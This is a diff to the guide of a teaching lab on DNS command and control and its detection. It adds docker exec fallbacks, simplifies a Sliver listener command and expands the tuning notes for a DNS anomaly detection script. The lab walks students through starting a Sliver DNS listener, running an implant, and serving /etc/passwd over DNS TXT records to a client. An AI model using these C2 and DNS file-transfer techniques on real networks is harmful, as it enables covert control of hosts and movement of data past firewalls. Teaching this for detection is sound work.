@@ -67,7 +67,7 @@ You need Docker and the lab files. These steps are for Windows with MobaXterm. O
 
 :::{.callout-tip collapse="true" title="Windows troubleshooting"}
 - **Docker Desktop asks to share files.** Accept, then run `make up` again. You may have to repeat this a few times.
-- **A `make ..._shell` command fails.** Run the Docker command printed at the top of the error message instead. Or put `winpty` in front of the make command, for example `winpty make c2_server_shell` instead of `make c2_server_shell`.
+- **A `make ..._shell` command fails.** Open the shell with Docker directly: `docker exec -it <container> /bin/sh` (`/bin/bash` for `c2_server`), for example `docker exec -it client /bin/sh`. If that also fails, put `winpty` in front of the command, for example `winpty docker exec -it client /bin/sh` or `winpty make client_shell`.
 :::
 
 ## What the lab contains
@@ -93,6 +93,8 @@ Before you start, check that the containers run and that DNS resolution works.
    ```bash
    make client_shell
    ```
+
+   If `make client_shell` fails, run `docker exec -it client /bin/sh` instead.
 
 2. Resolve a name:
 
@@ -142,6 +144,8 @@ In this part you are the attacker. You will see how DNS can carry a hidden commu
    make c2_server_shell
    ```
 
+   If `make c2_server_shell` fails, run `docker exec -it c2_server /bin/bash` instead.
+
 2. Start the Sliver client by typing `sliver`. You should see the Sliver banner:
 
    ```bash
@@ -169,7 +173,7 @@ In this part you are the attacker. You will see how DNS can carry a hidden commu
 To communicate over DNS, start a DNS listener on the attacker's domain, given as a fully qualified domain name (FQDN):
 
 ```bash
-sliver > dns --domains s.commandcontrol.com   --lport 53 -D -c
+sliver > dns --domains s.commandcontrol.com --lport 53
 
 [*] Starting DNS listener with parent domain(s) [s.commandcontrol.com.] ...
 
@@ -180,7 +184,6 @@ What the options do:
 
 - `--domains s.commandcontrol.com`: the domain used for DNS communication.
 - `--lport 53`: the listening port, 53, the standard DNS port.
-- `-D -c`: work around issues of a recent Sliver release (see [Sliver issue 1714](https://github.com/BishopFox/sliver/issues/1714#issuecomment-2437165100)).
 
 ### Step 3: Generate the implant
 
@@ -220,6 +223,8 @@ Optional challenge, after the lab: transfer it over DNS with a tool such as **DN
    ```bash
    make client_shell
    ```
+
+   If `make client_shell` fails, run `docker exec -it client /bin/sh` instead.
 
 2. Run the implant. Replace `TENDER_HOSPITAL` with the name of yours:
 
@@ -378,6 +383,8 @@ Check that the firewall lets only DNS traffic through.
    make firewall_shell
    ```
 
+   If `make firewall_shell` fails, run `docker exec -it firewall /bin/sh` instead.
+
 2. List the iptables rules:
 
    ```bash
@@ -399,6 +406,8 @@ The lab generates normal traffic: the client keeps resolving names from the top 
    ```bash
    make dns_internal_shell
    ```
+
+   If `make dns_internal_shell` fails, run `docker exec -it dns_internal /bin/sh` instead.
 
 2. Convert the binary logs to a readable format. `dnstap-read` turns them into YAML:
 
@@ -551,19 +560,35 @@ The script `analysis.py` looks for suspicious activity in the DNS logs.
 
 The script also flags some legitimate domains: false positives. To reduce them:
 
-1. Open `analysis.py` and read how it computes the score.
+1. Understand how the score works:
+   - For each FQDN, every metric is compared with its threshold. Some metrics are abnormal above it (entropy), others below it (vowel ratio).
+   - Each metric that crosses its threshold adds its **weight** to the FQDN's score.
+   - An FQDN is flagged when its score is greater than or equal to the **score threshold** (`4.5` at first).
+   - An SLD is listed when at least one of its FQDNs is flagged. The score printed for the SLD is the average over all its FQDNs, so it can be below the threshold.
 
-2. Change the weights and the threshold:
-   - **Weights** set how much each indicator counts in the score.
-   - **Threshold**: raise it to flag fewer domains, lower it to flag more.
-
-   For example, lower the weight of `non_letter_ratio` if it causes too many false positives. Or raise the threshold above its first value, `4.5`. Based on the output above, which value would make sense?
-
-3. Run the analysis again:
+2. List the settings you can change. The defaults come from `/analysis_config.yaml`:
 
    ```bash
-   python3 analysis.py
+   python3 analysis.py --help
    ```
+
+   Each metric has a `--<metric>-threshold` and a `--<metric>-weight` flag, for example `--non-letter-ratio-weight`.
+
+3. Run the analysis again with new values. For example, lower the weight of `non_letter_ratio` if it causes too many false positives, or raise the score threshold above `4.5`. Based on the output above, which value would make sense?
+
+   ```bash
+   python3 analysis.py --non-letter-ratio-weight 0.4 --threshold-score 5
+   ```
+
+   To keep your settings in a file, save them, edit the file, and pass it back:
+
+   ```bash
+   python3 analysis.py --dump-config > /tmp/tuned.yaml
+   vi /tmp/tuned.yaml
+   python3 analysis.py --config /tmp/tuned.yaml
+   ```
+
+   The Analysis Dashboard in the lab guide uses the same settings. Its **Export** button prints the command that matches your slider values.
 
 4. Check the result:
    - The `commandcontrol.com` domain must still be flagged.
@@ -616,7 +641,24 @@ A response policy zone (RPZ) lets a DNS server apply its own policy to answers: 
 
 Beyond command and control, DNS can also deliver files to a compromised host. The C2 server encodes a file in base64, splits it into 220-byte chunks, and serves each chunk as a TXT record response. The client queries each chunk by number until the server replies with `EOF`, then reassembles and decodes the file.
 
-### Step 1: Start the infiltration DNS server
+### Step 1: Free port 53 on the C2 server
+
+The infiltration server binds UDP/TCP port 53 — the same port the red-team Sliver DNS listener (`dns --lport 53`) is already using. Sliver runs as PID 1 in the container and holds the port, so the infiltration server can't bind it until you stop that listener. In the Sliver console, stop all jobs:
+
+```text
+sliver > jobs -K
+```
+
+If the client implant is still running, also stop it so its C2 queries don't flood the infiltration server on port 53:
+
+```bash
+make client_shell
+pkill -f shared-data
+```
+
+If `make client_shell` fails, run `docker exec -it client /bin/sh` instead.
+
+### Step 2: Start the infiltration DNS server
 
 On the C2 server, start the infiltration DNS server with a test file:
 
@@ -624,6 +666,10 @@ On the C2 server, start the infiltration DNS server with a test file:
 make c2_server_shell
 python3 /infiltration_dns_server.py /etc/passwd in.commandcontrol.com
 ```
+
+If `make c2_server_shell` fails, run `docker exec -it c2_server /bin/bash` instead.
+
+If you see `Port 53 is already in use`, go back and run `jobs -K` in the Sliver console first.
 
 You should see:
 
@@ -635,7 +681,7 @@ TCP DNS server started, listening for incoming connections...
 
 Keep this terminal open — the server must stay running.
 
-### Step 2: Query the first chunk manually
+### Step 3: Query the first chunk manually
 
 On the client, query for the first chunk to see what a single transfer looks like:
 
@@ -644,9 +690,11 @@ make client_shell
 dig +short 0.in.commandcontrol.com TXT
 ```
 
+If `make client_shell` fails, run `docker exec -it client /bin/sh` instead.
+
 You should get back a base64-encoded string — the first 220 characters of the encoded file.
 
-### Step 3: Download the complete file
+### Step 4: Download the complete file
 
 Save the following script on the client (or paste it directly into the shell) and run it. It queries each chunk in sequence and reassembles the file:
 
